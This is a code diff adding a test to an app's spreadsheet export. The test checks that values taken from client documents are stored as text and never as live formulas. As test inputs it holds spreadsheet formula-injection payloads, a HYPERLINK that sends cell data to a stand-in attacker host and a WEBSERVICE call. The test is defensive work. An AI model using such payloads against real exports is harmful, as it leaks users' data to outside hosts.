@@ -230,3 +230,21 @@ async def test_export_requires_auth(client: AsyncClient, db_session: AsyncSessio
     eng = await make_engagement(db_session, admin.firm_id)
     resp = await client.get(f"/api/engagements/{eng.engagement.id}/export/binder.pdf")
     assert resp.status_code == 401
+
+
+async def test_workpaper_never_writes_formulas(
+    client: AsyncClient, db_session: AsyncSession, admin: AuthedUser
+) -> None:
+    """Client names, payer names and values come from documents (and the model):
+    a leading "=" must stay text, not become a live formula (security review H1)."""
+    evil = '=HYPERLINK("http://attacker.example/?d="&B3,"Open")'
+    eng = await make_engagement(db_session, admin.firm_id, display_name=evil)
+    await add_document(db_session, None, eng, payer_name="=WEBSERVICE(\"http://x\")")
+    resp = await client.get(
+        f"/api/engagements/{eng.engagement.id}/export/workpaper.xlsx", headers=admin.headers
+    )
+    assert resp.status_code == 200, resp.text
+    wb = load_workbook(io.BytesIO(resp.content))
+    cells = [c for ws in wb.worksheets for row in ws.iter_rows() for c in row]
+    assert not [c.coordinate for c in cells if c.data_type == "f"]
+    assert any(c.value == evil for c in cells)
